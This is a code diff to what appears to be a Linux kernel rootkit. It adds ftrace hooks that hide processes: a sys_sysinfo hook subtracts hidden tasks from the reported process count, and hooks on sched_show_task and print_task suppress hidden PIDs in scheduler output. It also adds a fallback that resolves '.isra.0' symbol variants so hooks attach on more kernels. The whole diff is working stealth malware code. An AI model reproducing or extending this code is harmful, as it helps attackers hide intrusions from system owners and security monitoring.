@@ -35,6 +35,9 @@ sys64 real_m_bpf;
 sys64 real_m_recvmsg;
 sys64 real_m_lseek;
 sys64 real_m_statfs;
+#ifndef DISABLE_TASK_VIEW_HOOKS
+sys64 real_m_sysinfo;
+#endif
 sys64 real_m_unlinkat;
 
 #define PT_REGS_PARM1(x) ((x)->di)
@@ -675,6 +678,40 @@ static asmlinkage long m_statfs(struct pt_regs *regs)
 	return rv;
 }
 
+#ifndef DISABLE_TASK_VIEW_HOOKS
+static asmlinkage long m_sysinfo(struct pt_regs *regs)
+{
+	long rv = real_m_sysinfo(regs);
+	struct sysinfo __user *uinfo;
+
+	if (rv != 0)
+		return rv;
+
+	uinfo = (struct sysinfo __user *)PT_REGS_PARM1(regs);
+	if (uinfo) {
+		struct sysinfo info;
+		int count;
+
+		if (unlikely(copy_from_user(&info, uinfo,
+					    sizeof(struct sysinfo)))) {
+			prerr("Failed to copy sysinfo from user space\n");
+			return rv;
+		}
+
+		count = kv_hidden_tasks_count();
+		if (likely(info.procs >= count)) {
+			info.procs -= count;
+
+			if (unlikely(copy_to_user(uinfo, &info,
+						  sizeof(struct sysinfo))))
+				prerr("Failed to copy sysinfo to user space\n");
+		}
+	}
+
+	return rv;
+}
+#endif
+
 struct tcpudpdata {
 	struct seq_file *seq;
 	void *v;
@@ -850,6 +887,24 @@ static void m_account_system_time(struct task_struct *p, int hardirq_offset,
 	bool found = kv_find_hidden_task(p);
 	real_account_system_time(p, hardirq_offset, found ? 0 : cputime);
 }
+
+#ifndef DISABLE_TASK_VIEW_HOOKS
+static void (*real_sched_show_task)(struct task_struct *);
+static void m_sched_show_task(struct task_struct *task)
+{
+	if (!kv_find_hidden_pid(NULL, task->pid))
+		real_sched_show_task(task);
+}
+
+static void (*real_print_task)(struct seq_file *, struct rq *,
+			       struct task_struct *);
+static void m_print_task(struct seq_file *m, struct rq *rq,
+			 struct task_struct *task)
+{
+	if (!kv_find_hidden_pid(NULL, task->pid))
+		real_print_task(m, rq, task);
+}
+#endif
 
 static struct audit_buffer *(*real_audit_log_start)(struct audit_context *,
 						    gfp_t, int);
@@ -1178,6 +1233,14 @@ static int fh_resolve_hook_address(struct ftrace_hook *hook)
 	else
 		hook->address = _load_syscall_variant(ksp, hook->name);
 
+	if (!hook->address && !hook->syscall) {
+		char isra_name[256];
+
+		snprintf(isra_name, sizeof(isra_name), "%s.isra.0",
+			 hook->name);
+		hook->address = ksp->k_kallsyms_lookup_name(isra_name);
+	}
+
 	if (!hook->address) {
 		prerr("unresolved symbol: %s\n", hook->name);
 		return -ENOENT;
@@ -1356,6 +1419,9 @@ static struct ftrace_hook ft_hooks[] = {
 	{ _sys_arch("sys_recvmsg"), m_recvmsg, &real_m_recvmsg, true },
 	{ _sys_arch("sys_lseek"), m_lseek, &real_m_lseek, true },
 	{ _sys_arch("sys_statfs"), m_statfs, &real_m_statfs, true },
+#ifndef DISABLE_TASK_VIEW_HOOKS
+	{ _sys_arch("sys_sysinfo"), m_sysinfo, &real_m_sysinfo, true },
+#endif
 	{ _sys_arch("sys_unlinkat"), m_unlinkat, &real_m_unlinkat, true },
 	{ "tcp4_seq_show", m_tcp4_seq_show, &real_m_tcp4_seq_show },
 	{ "udp4_seq_show", m_udp4_seq_show, &real_m_udp4_seq_show },
@@ -1367,6 +1433,10 @@ static struct ftrace_hook ft_hooks[] = {
 	  &real_account_process_tick },
 	{ "account_system_time", m_account_system_time,
 	  &real_account_system_time },
+#ifndef DISABLE_TASK_VIEW_HOOKS
+	{ "sched_show_task", m_sched_show_task, &real_sched_show_task },
+	{ "print_task", m_print_task, &real_print_task },
+#endif
 	{ "audit_log_start", m_audit_log_start, &real_audit_log_start },
 	{ "filldir", m_filldir, &real_filldir },
 	{ "filldir64", m_filldir64, &real_filldir64 },
